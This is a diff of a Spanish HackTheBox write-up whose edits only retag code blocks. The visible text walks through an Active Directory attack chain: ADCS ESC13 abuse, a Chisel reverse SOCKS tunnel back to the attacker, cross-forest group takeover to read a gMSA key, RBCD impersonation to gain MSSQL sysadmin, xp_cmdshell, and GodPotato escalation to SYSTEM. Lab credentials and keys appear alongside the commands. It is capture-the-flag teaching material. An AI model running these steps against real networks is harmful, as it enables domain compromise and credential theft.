@@ -31,7 +31,7 @@ Lo que sale es un **controlador de dominio** de libro, `DC1` del dominio `ping.h
 
 Como paso de escribir el `/etc/hosts` a manini, tiro de [netexec](https://www.netexec.wiki/), que con `--generate-hosts-file` me deja en un fichero la línea ya montada con la IP, el FQDN, el dominio y el nombre del equipo.
 
-```
+```bash
 netexec smb $target --generate-hosts-file hosts
 ```
 
@@ -39,7 +39,7 @@ netexec smb $target --generate-hosts-file hosts
 
 El banner repite lo del escaneo (`dc1`, `ping.htb`) y trae un regalito, `(NTLM:False)`, o sea que alguien se ha tomado la molestia de apagar el NTLM y aquí va a tocar hacerlo todo por Kerberos. La línea que ha generado la pongo al principio de mi `/etc/hosts`.
 
-```
+```bash
 cat hosts /etc/hosts | sudo sponge /etc/hosts
 ```
 
@@ -59,7 +59,7 @@ Kerberos mete la hora del cliente, cifrada, en cada petición de ticket, y el KD
 
 Con ese desfase el KDC no me va a dar ni la hora (nunca mejor dicho), así que antes de nada pongo mi reloj al del DC.
 
-```
+```bash
 sudo ntpdate dc1.ping.htb
 ```
 
@@ -73,7 +73,7 @@ HTB entrega la máquina con las credenciales de una cuenta de dominio, `c.robert
 
 Las pruebo contra SMB con `netexec` tal cual, por inercia, sabiendo que por defecto va con NTLM y que el banner ya me había avisado.
 
-```
+```bash
 netexec smb dc1.ping.htb -u c.roberts -p AssumedBreach123
 ```
 
@@ -83,7 +83,7 @@ Y efectivamente, el DC me escupe un `STATUS_NOT_SUPPORTED`, que rechaza el méto
 
 Bueno, pues con `-k` obligo a `netexec` a autenticarse por Kerberos y repito, primero contra SMB y luego contra LDAP.
 
-```
+```bash
 netexec smb dc1.ping.htb -u c.roberts -p AssumedBreach123 -k
 netexec ldap dc1.ping.htb -u c.roberts -p AssumedBreach123 -k
 ```
@@ -98,7 +98,7 @@ Ahora sí salen los dos `[+]`. Entre una prueba y otra solo he cambiado el proto
 
 A `netexec` no le ha hecho falta nada más porque trae su propio Kerberos, pero el resto de herramientas (`evil-winrm` la primera) tiran de la librería del sistema, y esa necesita un `/etc/krb5.conf` que le diga cuál es el realm y a qué KDC pedirle los tickets. Me lo ahorro también, porque el propio `netexec` lo genera con `--generate-krb5-file` y yo solo tengo que copiarlo a su sitio.
 
-```
+```bash
 netexec smb dc1.ping.htb --generate-krb5-file krb5.conf
 sudo cp krb5.conf /etc/krb5.conf
 ```
@@ -111,7 +111,7 @@ Antes de usarlo le meto a `[libdefaults]` la opción [`dns_canonicalize_hostname
 
 El `sed` busca la cabecera `[libdefaults]` y mete la línea justo debajo, y con `-i.bak` me deja una copia del fichero anterior en `/etc/krb5.conf.bak` por si la lío. El `grep -A4` es solo para ver cómo ha quedado.
 
-```
+```bash
 sudo sed -i.bak '/^\[libdefaults\]/a\    dns_canonicalize_hostname = false' /etc/krb5.conf
 grep -A4 '^\[libdefaults\]' /etc/krb5.conf
 ```
@@ -134,7 +134,7 @@ sudo mv /etc/krb5.conf.bak /etc/krb5.conf
 
 Ya con el cliente apañado le pido al KDC el **TGT** de `c.roberts` con [impacket-getTGT](https://github.com/fortra/impacket), que recibe las credenciales como `dominio/usuario:contraseña` y deja el ticket en un fichero `ccache`, de donde lo van a leer todas las herramientas que no se lo piden por su cuenta.
 
-```
+```bash
 impacket-getTGT ping.htb/c.roberts:AssumedBreach123
 ```
 
@@ -146,7 +146,7 @@ El ticket queda guardado en `c.roberts.ccache`, en el directorio de trabajo.
 
 Con el ticket en la mano voy a por el `5985`, a ver si con este usuario tengo ya shell y me ahorro el resto. Tiro de [evil-winrm](https://github.com/Hackplayers/evil-winrm) con el host en `-i`, el realm en `-r` (que de paso le activa Kerberos) y el fichero del ticket en `-K`, en mayúscula.
 
-```
+```bash
 evil-winrm -i dc1.ping.htb -r PING.HTB -K c.roberts.ccache
 ```
 
@@ -154,7 +154,7 @@ evil-winrm -i dc1.ping.htb -r PING.HTB -K c.roberts.ccache
 
 Pues no, no iba a ser tan fácil. La conexión muere con un `Invalid token was supplied` de GSSAPI, un error de esos que te dicen que algo ha fallado y te dejan a ti adivinar el qué. Antes de ponerme a tocar configuración a lo loco miro con `klist` qué hay ahora mismo en el fichero de tickets.
 
-```
+```bash
 klist -c c.roberts.ccache
 ```
 
@@ -164,7 +164,7 @@ Además del TGT hay un ticket nuevo para `HTTP/dc1.ping.htb@PING.HTB`, que es el
 
 En un DC, por defecto, por WinRM solo entran los administradores y los miembros de [Remote Management Users](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/manage/understand-security-groups#remote-management-users). Le pregunto al LDAP quién hay en ese grupo.
 
-```
+```bash
 netexec ldap dc1.ping.htb -u c.roberts -p AssumedBreach123 -k --groups "Remote Management Users"
 ```
 
@@ -180,7 +180,7 @@ El grupo está vacío, `c.roberts` no está dentro (ni él ni nadie) y el portaz
 
 Como me he quedado sin shell, toca hacer los deberes y enumerar el dominio por LDAP. Empiezo por los usuarios con `--users`, y con `--users-export` me guardo la lista de nombres en `users.txt`, que nunca se sabe.
 
-```
+```bash
 netexec ldap dc1.ping.htb -u c.roberts -p AssumedBreach123 -k --users
 netexec ldap dc1.ping.htb -u c.roberts -p AssumedBreach123 -k --users-export users.txt
 ```
@@ -212,7 +212,7 @@ for g in "IT" "CA Managers" "HR" "Finance" "TempWinRMAccess"; do netexec ldap dc
 
 Para pescar al que falta le pido directamente el atributo `member` del grupo con `--query`, que recibe un filtro LDAP y los atributos que quiero de vuelta.
 
-```
+```bash
 netexec ldap dc1.ping.htb -u c.roberts -p AssumedBreach123 -k --query "(cn=CA Managers)" "member"
 ```
 
@@ -224,7 +224,7 @@ El tercero en cuestión es un objeto del contenedor [ForeignSecurityPrincipals](
 
 Lo compruebo por los dos lados: con `--get-sid` saco el SID de `ping.htb` para ver que efectivamente es otro, y con `--dc-list` enumero los controladores de dominio y las relaciones de confianza.
 
-```
+```bash
 netexec ldap dc1.ping.htb -u c.roberts -p AssumedBreach123 -k --get-sid
 netexec ldap dc1.ping.htb -u c.roberts -p AssumedBreach123 -k --dc-list
 ```
@@ -243,7 +243,7 @@ De la lista de grupos me había quedado también con que `Cert Publishers`, que 
 
 Primero confirmo que hay una CA con el módulo `adcs` de `netexec`.
 
-```
+```bash
 netexec ldap dc1.ping.htb -u c.roberts -p AssumedBreach123 -k -M adcs
 ```
 
@@ -253,11 +253,11 @@ La hay, se llama `ping-DC1-CA` y vive en el propio `dc1.ping.htb`.
 
 Para verle la configuración paso a [certipy](https://github.com/ly4k/Certipy), donde `find` enumera la CA y sus plantillas, `-vulnerable` deja solo las que tienen alguna debilidad conocida y `-stdout` lo saca por pantalla. El ticket va en `KRB5CCNAME` y con `-k` lo usa, y como aquí todo va por nombre le indico el servidor de la CA y el DC con `-target` y `-dc-host`, y la IP del DC con `-dc-ip`.
 
-```
+```bash
 KRB5CCNAME=c.roberts.ccache certipy-ad find -vulnerable -stdout -k -target dc1.ping.htb -dc-host dc1.ping.htb -dc-ip 10.129.90.150
 ```
 
-```
+```console
 KRB5CCNAME=c.roberts.ccache certipy-ad find -vulnerable -stdout -k -target dc1.ping.htb -dc-host dc1.ping.htb -dc-ip 10.129.90.150
 Certipy v5.0.4 - by Oliver Lyak (ly4k)
 
@@ -360,7 +360,7 @@ En `User Enrollable Principals` el propio `certipy` confirma que mi usuario pued
 
 Todo esto se puede sacar también con [**BloodHound**](https://github.com/SpecterOps/BloodHound), que lo pinta en forma de grafo, y a mí me gusta tener las dos vistas. La recogida la hago con [rusthound-ce](https://github.com/g0h4n/RustHound-CE), con `-k` para usar el ticket de Kerberos, `--ldaps` para ir por LDAPS y `--zip` para que lo deje todo empaquetado y listo para importar.
 
-```
+```bash
 KRB5CCNAME=c.roberts.ccache rusthound-ce -d ping.htb -k -f dc1.ping.htb --zip --ldaps
 ```
 
@@ -384,7 +384,7 @@ La confianza con `pong.htb` aparece como un `CrossForestTrust`, y al buscar `pon
 
 Y como no me suelo fiar de una sola herramienta, le pregunto directamente al directorio con el `get writable` de [bloodyAD](https://github.com/CravateRouge/bloodyAD), que devuelve los objetos sobre los que la cuenta puede escribir algo.
 
-```
+```bash
 KRB5CCNAME=c.roberts.ccache bloodyAD --host dc1.ping.htb -d ping.htb -k get writable
 ```
 
@@ -404,7 +404,7 @@ La teoría de ESC13 (las políticas de emisión, los OID y el vínculo con el gr
 
 El certificado lo pido con `certipy-ad req`, con la CA en `-ca` y la plantilla en `-template`. Esta vez le añado `-target-ip` con la dirección de la CA, para que no se me vuelva a ir de excursión a la `192.168.2.1` como al enumerar.
 
-```
+```bash
 KRB5CCNAME=c.roberts.ccache certipy-ad req -k -target dc1.ping.htb -target-ip 10.129.245.56 -dc-host dc1.ping.htb -dc-ip 10.129.245.56 -ca ping-DC1-CA -template TemporaryWinRM
 ```
 
@@ -412,7 +412,7 @@ KRB5CCNAME=c.roberts.ccache certipy-ad req -k -target dc1.ping.htb -target-ip 10
 
 La CA lo emite sin pedirle aprobación a nadie, a nombre de `C.Roberts@ping.htb`, y `certipy` me lo deja con su clave privada en `c.roberts.pfx`. Con ese fichero me autentico ante el KDC con `certipy-ad auth`, que usa [**PKINIT**](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-pkca/d0cf1763-3541-4008-a75f-a577fa5e8c5b), la extensión de Kerberos que acepta un certificado en lugar de la contraseña.
 
-```
+```bash
 certipy-ad auth -pfx c.roberts.pfx -dc-ip 10.129.245.56
 ```
 
@@ -420,7 +420,7 @@ certipy-ad auth -pfx c.roberts.pfx -dc-ip 10.129.245.56
 
 El KDC lo acepta y `certipy` guarda el TGT nuevo en `c.roberts.ccache`, pisando el que tenía. De paso recupera el hash NT, que aquí me da bastante igual porque la contraseña ya me la habían dado. Ahora repito **exactamente el mismo comando** de `evil-winrm` que antes me dio el portazo, sin tocarle un parámetro, para que la única diferencia sea el ticket, y una vez dentro miro los grupos con `whoami /groups`.
 
-```
+```bash
 evil-winrm -i dc1.ping.htb -r PING.HTB -K c.roberts.ccache
 whoami /groups
 ```
@@ -477,7 +477,7 @@ El fichero define una sesión de tipo `RestrictedRemoteServer` en modo `Constrai
 
 Según el `--dc-list`, `dc2.pong.htb` está en `192.168.2.2`, esa red a la que DC1 llega y yo no. Como ya tengo shell en DC1 lo uso de salida y monto un túnel con [**Chisel**](https://github.com/jpillora/chisel). En mi equipo arranco el servidor con `--reverse`, que permite que sea el cliente el que abra el túnel hacia atrás.
 
-```
+```bash
 ./chisel_1.12.0_linux_amd64 server --port 8081 --reverse
 ```
 
@@ -485,7 +485,7 @@ Según el `--dc-list`, `dc2.pong.htb` está en `192.168.2.2`, esa red a la que D
 
 Subo el binario de Windows a `C:\ProgramData` por la misma sesión de WinRM y lo lanzo como cliente contra mi IP de la VPN. Con `R:socks` le pide al servidor un proxy **SOCKS5** inverso, que se queda escuchando en mi `127.0.0.1:1080` y saca por DC1 todo lo que yo le mande.
 
-```
+```powershell
 upload chisel.exe C:\ProgramData\c.exe
 C:\ProgramData\c.exe client 10.10.17.14:8081 R:socks
 ```
@@ -507,7 +507,7 @@ echo 'socks5 127.0.0.1 1080' | sudo tee -a /etc/proxychains4.conf
 
 Y para ver si el invento funciona lanzo `netexec` contra DC2 a través de `proxychains`, con `-q` para que no me ensucie la salida con sus mensajes.
 
-```
+```bash
 proxychains -q netexec smb 192.168.2.2
 ```
 
@@ -521,7 +521,7 @@ DC2 contesta por el túnel, se presenta como `DC2` de `pong.htb` y trae el mismo
 
 Como Kerberos necesita el nombre del servidor para pedir el ticket, meto DC2 en el `/etc/hosts` con el mismo `--generate-hosts-file` que usé para DC1.
 
-```
+```bash
 proxychains -q netexec smb 192.168.2.2 --generate-hosts-file hosts-dc2
 cat hosts-dc2 /etc/hosts | sudo sponge /etc/hosts
 cat /etc/hosts
@@ -533,7 +533,7 @@ El fichero queda con la entrada de DC2, `192.168.2.2 DC2.pong.htb pong.htb DC2`,
 
 La cuenta `c.roberts` es de `ping.htb` y la confianza con `pong.htb` es bidireccional, así que debería poder autenticarme contra DC2 con ella. A `netexec` hay que indicarle el dominio de la cuenta con `-d`, porque por defecto la busca en el dominio del servidor.
 
-```
+```bash
 proxychains -q netexec smb dc2.pong.htb -u c.roberts -p AssumedBreach123 -d ping.htb -k
 ```
 
@@ -547,7 +547,7 @@ El `/etc/krb5.conf` que generé al principio solo conoce `PING.HTB` y ahora me h
 
 ![](image-20261128-122500.png)
 
-```
+```ini
 [libdefaults]
     default_realm = PING.HTB
     dns_lookup_kdc = false
@@ -583,7 +583,7 @@ Le he añadido el bloque `PONG.HTB` en `[realms]`, con `dc2.pong.htb` como KDC, 
 
 Ahora que llego a DC2 puedo salir de dudas con el perfil de `Pong_gMSA$` que había en DC1, y para eso está el `--gmsa` de `netexec`, que lista estas cuentas, intenta leerles la contraseña con mi usuario y dice quién está autorizado a hacerlo. Ponerse a romper esa contraseña es perder el tiempo porque es aleatoria, pero el directorio se la entrega tan tranquilo a quien la cuenta tenga apuntado en `PrincipalsAllowedToReadPassword`.
 
-```
+```bash
 proxychains -q netexec ldap dc2.pong.htb -u c.roberts -p AssumedBreach123 -d ping.htb -k --gmsa
 ```
 
@@ -591,7 +591,7 @@ proxychains -q netexec ldap dc2.pong.htb -u c.roberts -p AssumedBreach123 -d pin
 
 `pong.htb` tiene una gMSA y es `Pong_gMSA$`, supuesto cerrado. Con `c.roberts` no puedo leerla (el campo `NTLM` devuelve `<no read permissions>`), pero `PrincipalsAllowedToReadPassword` trae un nombre, `gMSA Managers`, y lo siguiente es mirar quién está en ese grupo.
 
-```
+```bash
 proxychains -q netexec ldap dc2.pong.htb -u c.roberts -p AssumedBreach123 -d ping.htb -k --groups "gMSA Managers"
 ```
 
@@ -603,7 +603,7 @@ Otro grupo vacío, que en esta máquina deben de ir de oferta, y me toca mirar *
 
 Para eso, y para ponerles nombre de una vez a los SID `1104`, `1123` y `1124` que tenía pendientes, repito la recogida de BloodHound contra DC2 con `-d pong.htb` y `-f dc2.pong.htb`. Aquí se nota el `krb5.conf` de dos realms, porque `rusthound-ce` usa la librería del sistema y tiene que convertir mi ticket de `PING.HTB` en uno para `ldap/dc2.pong.htb`. Dejo `proxychains` sin el `-q` para ver por dónde pasa.
 
-```
+```bash
 KRB5CCNAME=c.roberts.ccache proxychains rusthound-ce -d pong.htb -f dc2.pong.htb -u C.Roberts -p AssumedBreach123 -k --zip
 ```
 
@@ -623,7 +623,7 @@ El nodo de `Pong_gMSA$` trae además como descripción `JEA Enabled gMSA on DC1`
 
 Igual que hice en DC1, contrasto con el `get writable` de `bloodyAD`, ahora contra el directorio de `pong.htb`.
 
-```
+```bash
 KRB5CCNAME=c.roberts.ccache proxychains bloodyAD --host DC2.pong.htb -d pong.htb -k get writable
 ```
 
@@ -641,7 +641,7 @@ Para leer la contraseña tengo que estar dentro de `gMSA Managers`, y siendo el 
 
 Lo confirmo en el propio objeto, pidiéndole a `bloodyAD` el atributo `groupType`.
 
-```
+```bash
 KRB5CCNAME=c.roberts.ccache proxychains -q bloodyAD --host DC2.pong.htb -d pong.htb -k get object "CN=gMSA Managers,CN=Users,DC=Pong,DC=htb" --attr groupType
 ```
 
@@ -661,7 +661,7 @@ Según la tabla, el único ámbito que acepta cuentas de otro bosque es el **loc
 
 Antes de eso me faltan permisos, porque como propietario lo único que puedo tocar es la DACL. Pues la toco, y con `add genericAll` me doy **control total** sobre el grupo. Mi cuenta la indico por su SID, porque en `pong.htb` `c.roberts` no existe como objeto.
 
-```
+```bash
 KRB5CCNAME=c.roberts.ccache proxychains -q bloodyAD --host DC2.pong.htb -d pong.htb -k add genericAll "CN=gMSA Managers,CN=Users,DC=Pong,DC=htb" S-1-5-21-750635624-2058721901-1932338391-2617
 ```
 
@@ -681,7 +681,7 @@ KRB5CCNAME=c.roberts.ccache proxychains -q bloodyAD --host DC2.pong.htb -d pong.
 
 Los dos cambios entran sin rechistar, y con el grupo ya convertido en local de dominio me añado como miembro con `add groupMember`, otra vez por SID.
 
-```
+```bash
 KRB5CCNAME=c.roberts.ccache proxychains -q bloodyAD --host DC2.pong.htb -d pong.htb -k add groupMember "CN=gMSA Managers,CN=Users,DC=Pong,DC=htb" S-1-5-21-750635624-2058721901-1932338391-2617
 ```
 
@@ -693,7 +693,7 @@ El SID de `c.roberts` aparece ya entre los miembros de `gMSA Managers`.
 
 Si repito ahora el `--gmsa` me va a seguir diciendo que nanai. Los grupos van dentro del [PAC](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-pac/166d8064-c863-41e1-9c23-edaaa5f36962) del ticket y se calculan al emitirlo, y el que tengo en `c.roberts.ccache` es de antes de meterme en el grupo. Pido un TGT nuevo, que pisa el fichero, y repito la consulta con `--use-kcache` para que `netexec` use la identidad del ccache que hay en `KRB5CCNAME`.
 
-```
+```bash
 impacket-getTGT ping.htb/c.roberts:AssumedBreach123
 KRB5CCNAME=c.roberts.ccache proxychains -q netexec ldap pong.htb --use-kcache --gmsa
 ```
@@ -712,7 +712,7 @@ pipx install --force git+https://github.com/Pennyw0rth/NetExec
 
 Para autenticarme como la gMSA tiro de su **clave AES256**, que `impacket-getTGT` acepta en `-aesKey` en lugar de la contraseña. La petición va por `proxychains` porque el KDC de `PONG.HTB` es DC2 y solo llego a él por el túnel.
 
-```
+```bash
 proxychains impacket-getTGT -aesKey 725f29ca3b45942c57a4e8576532f0262c55edfdce59bdcd4b411f4566ea1aa6 'pong.htb/Pong_gMSA$'
 ```
 
@@ -720,7 +720,7 @@ proxychains impacket-getTGT -aesKey 725f29ca3b45942c57a4e8576532f0262c55edfdce59
 
 El ticket queda en `Pong_gMSA$.ccache`, y antes de hacer nada con él lo pruebo contra el SMB de DC2.
 
-```
+```bash
 KRB5CCNAME='pong_gMSA$.ccache' proxychains -q netexec smb dc2.pong.htb --use-kcache
 ```
 
@@ -730,7 +730,7 @@ KRB5CCNAME='pong_gMSA$.ccache' proxychains -q netexec smb dc2.pong.htb --use-kca
 
 Con la gMSA en el bolsillo voy a por el endpoint de JEA. Entre la descripción de la cuenta (`JEA Enabled gMSA on DC1`) y el `JEA.pssc` sé que se llama `restricted` y que está en DC1. `evil-winrm-py`, la versión en Python de `evil-winrm`, admite en `-c` el nombre de la configuración de sesión a la que conectarse en lugar de `Microsoft.PowerShell`, que es [el endpoint de PowerShell remoto por defecto](https://learn.microsoft.com/en-us/powershell/scripting/security/remoting/jea/register-jea). El `proxychains` sigue haciendo falta aunque vaya contra DC1, porque el ticket es de `PONG.HTB` y el cliente tiene que pasar por el KDC de DC2 para sacar el inter-realm hacia `PING.HTB`.
 
-```
+```bash
 KRB5CCNAME='Pong_gMSA$.ccache' proxychains -q evil-winrm-py -i dc1.ping.htb -k -c restricted
 ```
 
@@ -752,7 +752,7 @@ Un endpoint de JEA se configura por dos lados: qué comandos ve el usuario y qu�
 
 Compruebo el modo desde dentro, listo los comandos que tengo y pruebo otra vez el `whoami`, pero esta vez metido en un script block que invoco con el operador `&`.
 
-```
+```powershell
 $ExecutionContext.SessionState.LanguageMode
 Get-Command
 &{ whoami }
@@ -768,7 +768,7 @@ El modo es `ConstrainedLanguage` y `Get-Command` solo lista los ocho comandos qu
 
 El perfil de `Pong_gMSA$`, que antes solo podía mirar desde la puerta, ahora lo puedo leer. Lo recorro con un `tree /f`, y el `Out-String` es para que la sesión me devuelva la salida como texto.
 
-```
+```powershell
 &{ tree 'C:\Users\Pong_gMSA$' /f | Out-String }
 ```
 
@@ -776,7 +776,7 @@ El perfil de `Pong_gMSA$`, que antes solo podía mirar desde la puerta, ahora lo
 
 Lo único que hay son dos ficheros en `Documents`, `ITAccess.psrc` y `JEAconfig_backup.pssc`.
 
-```
+```powershell
 &{ Get-Content 'C:\Users\Pong_gMSA$\Documents\JEAconfig_backup.pssc' | Out-String }
 ```
 
@@ -784,7 +784,7 @@ Lo único que hay son dos ficheros en `Documents`, `ITAccess.psrc` y `JEAconfig_
 
 `JEAconfig_backup.pssc` es otra configuración de sesión, distinta de la de `C:\ProgramData`. Como autor figura `Pong\C.Carlssen`, y en `RoleDefinitions` esa misma cuenta recibe el rol `ITAccess`.
 
-```
+```powershell
 &{ Get-Content 'C:\Users\Pong_gMSA$\Documents\ITAccess.psrc' | Out-String }
 ```
 
@@ -796,7 +796,7 @@ Lo único que hay son dos ficheros en `Documents`, `ITAccess.psrc` y `JEAconfig_
 
 Me queda por mirar el historial de PowerShell, que [PSReadLine guarda por usuario](https://learn.microsoft.com/en-us/powershell/module/psreadline/about/about_psreadline) en un fichero de texto de su perfil y que es de esos sitios donde siempre hay que mirar.
 
-```
+```powershell
 &{ Get-Content 'C:\Users\Pong_gMSA$\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt' | Out-String }
 ```
 
@@ -919,7 +919,7 @@ El historial es una fantasía, porque entre comandos de administración, un `pin
 
 Pido su TGT con esa contraseña, también por `proxychains`.
 
-```
+```bash
 proxychains impacket-getTGT 'pong.htb/c.carlssen:A()DUJ!@414'
 ```
 
@@ -927,7 +927,7 @@ proxychains impacket-getTGT 'pong.htb/c.carlssen:A()DUJ!@414'
 
 El KDC de `PONG.HTB` me lo da, o sea que la contraseña del historial sigue vigente y nadie la ha cambiado, y lo valido contra SMB.
 
-```
+```bash
 KRB5CCNAME=c.carlssen.ccache proxychains -q netexec smb dc2.pong.htb --use-kcache
 ```
 
@@ -935,7 +935,7 @@ KRB5CCNAME=c.carlssen.ccache proxychains -q netexec smb dc2.pong.htb --use-kcach
 
 Funciona, y abro la sesión de WinRM contra DC2 con `evil-winrm-py`, esta vez sobre el endpoint normal y sin inventos.
 
-```
+```bash
 KRB5CCNAME=c.carlssen.ccache proxychains -q evil-winrm-py -i dc2.pong.htb -k
 ```
 
@@ -947,7 +947,7 @@ Y ya estoy en DC2 como `pong\c.carlssen`.
 
 Con DC2 hasta ahora solo había hablado por SMB y LDAP a través del túnel, sin un triste escaneo de puertos, y ya desde dentro listo lo que tiene en escucha con `netstat -ano`, filtrado por `LISTENING`.
 
-```
+```powershell
 netstat -ano | findstr LISTEN
 ```
 
@@ -961,7 +961,7 @@ Entre los puertos habituales de un DC aparece el `1433`, el de **Microsoft SQL S
 
 Borro el ccache de `c.carlssen` y pido un TGT nuevo antes de consultar el directorio.
 
-```
+```bash
 rm c.carlssen.ccache
 proxychains impacket-getTGT 'pong.htb/c.carlssen:A()DUJ!@414'
 ```
@@ -970,7 +970,7 @@ proxychains impacket-getTGT 'pong.htb/c.carlssen:A()DUJ!@414'
 
 Para que un cliente se autentique por Kerberos contra SQL Server, el servicio tiene que tener un SPN registrado [en la cuenta con la que corre](https://learn.microsoft.com/en-us/sql/database-engine/configure-windows/register-a-service-principal-name-for-kerberos-connections), y eso me chiva quién está detrás. Busco en `pong.htb` las cuentas con un SPN `MSSQLSvc` con el `get search` de `bloodyAD`, que recibe el filtro LDAP en `--filter` y los atributos que quiero en `--attr`.
 
-```
+```bash
 KRB5CCNAME=c.carlssen.ccache proxychains -q bloodyAD -k --host dc2.pong.htb -d pong.htb get search --filter '(servicePrincipalName=MSSQLSvc*)' --attr sAMAccountName,servicePrincipalName
 ```
 
@@ -978,7 +978,7 @@ KRB5CCNAME=c.carlssen.ccache proxychains -q bloodyAD -k --host dc2.pong.htb -d p
 
 El SPN `mssqlsvc/dc2.pong.htb` cuelga de `svc_sql`, una cuenta de la OU `Service Accounts`, o sea que el SQL Server de DC2 corre con esa cuenta de dominio. Y ya que estoy, miro con `get writable` sobre qué puede escribir `c.carlssen`.
 
-```
+```bash
 KRB5CCNAME=c.carlssen.ccache proxychains -q bloodyAD -k --host dc2.pong.htb -d pong.htb get writable
 ```
 
@@ -990,7 +990,7 @@ Aparte de lo habitual, `c.carlssen` puede escribir sobre **tres cuentas de servi
 
 Antes de abusar de eso quiero saber qué pinta `c.carlssen` dentro del servidor. El caso es que `impacket-mssqlclient` monta el SPN con el puerto (`MSSQLSvc/dc2.pong.htb:1433`) y el que está registrado va sin él, así que pido el ticket de servicio por separado con `impacket-getST` y le doy el SPN exacto en `-spn`.
 
-```
+```bash
 KRB5CCNAME=c.carlssen.ccache proxychains -q impacket-getST -k -no-pass -spn 'mssqlsvc/dc2.pong.htb' pong.htb/c.carlssen
 ```
 
@@ -998,7 +998,7 @@ KRB5CCNAME=c.carlssen.ccache proxychains -q impacket-getST -k -no-pass -spn 'mss
 
 El ticket se guarda en su propio ccache, `c.carlssen@mssqlsvc_dc2.pong.htb@PONG.HTB.ccache`, y `impacket-mssqlclient` lo acepta aunque el SPN vaya sin puerto, porque al buscar en el ccache compara el nombre del host. El `-windows-auth` es para que use la autenticación integrada de Windows en lugar de la propia de SQL Server.
 
-```
+```bash
 KRB5CCNAME='c.carlssen@mssqlsvc_dc2.pong.htb@PONG.HTB.ccache' proxychains -q impacket-mssqlclient -no-pass -k -windows-auth dc2.pong.htb
 ```
 
@@ -1006,7 +1006,7 @@ KRB5CCNAME='c.carlssen@mssqlsvc_dc2.pong.htb@PONG.HTB.ccache' proxychains -q imp
 
 Entro en un Microsoft SQL Server 2022 como `pong\C.Carlssen`, pero con el usuario `guest` en `master`, que es lo que te toca cuando no tienes usuario propio en la base de datos. Miro si por lo menos soy `sysadmin` y qué logins hay.
 
-```
+```sql
 SELECT IS_SRVROLEMEMBER('sysadmin');
 enum_logins
 ```
@@ -1015,7 +1015,7 @@ enum_logins
 
 `IS_SRVROLEMEMBER('sysadmin')` devuelve un `0` bien redondo, y en la lista solo están `sa` y el grupo `BUILTIN\Users`, que será por donde entro. Así no hago nada en el servidor, de modo que busco **quién lo administra** tirando de grupos del directorio que lleven `sql` o `database` en el nombre.
 
-```
+```bash
 KRB5CCNAME=c.carlssen.ccache proxychains -q bloodyAD -k --host dc2.pong.htb -d pong.htb get search --filter '(&(objectClass=group)(|(cn=*sql*)(cn=*database*)))' --attr cn,member
 ```
 
@@ -1029,7 +1029,7 @@ Poder escribir sobre `svc_sql` me deja configurarle una **RBCD** (*Resource-Base
 
 El atributo lo escribe `bloodyAD add rbcd`, con la cuenta del servicio primero (`svc_sql`) y después la que va a poder delegar, que tiene que ser una de la que yo tenga la clave. `Pong_gMSA$` me viene de perlas, que para algo le saqué las claves.
 
-```
+```bash
 KRB5CCNAME=c.carlssen.ccache proxychains -q bloodyAD -k --host dc2.pong.htb -d pong.htb add rbcd svc_sql 'Pong_gMSA$'
 ```
 
@@ -1041,7 +1041,7 @@ El atributo estaba vacío y `bloodyAD` le crea el descriptor de seguridad. Desde
 
 De los dos de `Database Admins` me quedo con `p.reiner`. `impacket-getST` hace los dos pasos de S4U si le paso en `-impersonate` a quién suplantar, así que me autentico con el ccache de la gMSA y pido el ticket para el SPN del SQL a su nombre.
 
-```
+```bash
 ls *.ccache
 KRB5CCNAME='Pong_gMSA$.ccache' proxychains -q impacket-getST -k -no-pass 'pong.htb/Pong_gMSA$' -impersonate p.reiner -spn mssqlsvc/dc2.pong.htb
 ```
@@ -1050,7 +1050,7 @@ KRB5CCNAME='Pong_gMSA$.ccache' proxychains -q impacket-getST -k -no-pass 'pong.h
 
 Se ven las dos peticiones, `S4U2self` y `S4U2Proxy`, y el ticket queda en `p.reiner@mssqlsvc_dc2.pong.htb@PONG.HTB.ccache`. Vuelvo a entrar al servidor con él y repito la consulta del rol.
 
-```
+```bash
 KRB5CCNAME='p.reiner@mssqlsvc_dc2.pong.htb@PONG.HTB.ccache' proxychains -q impacket-mssqlclient -no-pass -k -windows-auth dc2.pong.htb
 
 SELECT IS_SRVROLEMEMBER('sysadmin');
@@ -1064,7 +1064,7 @@ Ahora el prompt dice `pong\P.Reiner` con el usuario `dbo` en `master`, y `IS_SRV
 
 Y siendo `sysadmin` ya se sabe lo que toca, [xp_cmdshell](https://learn.microsoft.com/en-us/sql/relational-databases/system-stored-procedures/xp-cmdshell-transact-sql), el procedimiento almacenado que le pasa una cadena al intérprete de comandos de Windows y devuelve la salida. Viene deshabilitado, pero `mssqlclient` trae un `enable_xp_cmdshell` que lo activa con `sp_configure`.
 
-```
+```sql
 enable_xp_cmdshell
 xp_cmdshell whoami
 ```
@@ -1073,7 +1073,7 @@ xp_cmdshell whoami
 
 La primera llamada falla porque todavía estaba apagado. Después del `enable_xp_cmdshell`, el `whoami` devuelve `pong\svc_sql`, la cuenta con la que corre el servicio y con la que se va a ejecutar todo lo que lance desde aquí. Ya tengo **ejecución de comandos en DC2**, y lo siguiente es mirarle los privilegios a esa cuenta.
 
-```
+```sql
 xp_cmdshell "whoami /priv"
 ```
 
@@ -1089,11 +1089,11 @@ Entre los que tiene habilitados está **SeImpersonatePrivilege**.
 
 Lo descargo en mi equipo y lo subo al `C:\ProgramData` de DC2 por la sesión de WinRM de `c.carlssen`. Como quien lo va a ejecutar es `svc_sql`, le doy lectura y ejecución a `Everyone` con `icacls` y me quito de problemas.
 
-```
+```bash
 wget https://github.com/BeichenDream/GodPotato/releases/download/V1.20/GodPotato-NET4.exe
 ```
 
-```
+```powershell
 cd C:\ProgramData
 upload GodPotato-NET4.exe gp.exe
 icacls .\gp.exe /grant Everyone:RX
@@ -1103,7 +1103,7 @@ icacls .\gp.exe /grant Everyone:RX
 
 Desde la sesión de SQL lo lanzo con `xp_cmdshell`, pasándole en `-cmd` lo que quiero que ejecute con el token que consiga.
 
-```
+```sql
 xp_cmdshell C:\ProgramData\gp.exe -cmd "whoami"
 ```
 
@@ -1115,7 +1115,7 @@ GodPotato consigue su token de `NT AUTHORITY\SYSTEM`, arranca el proceso con él
 
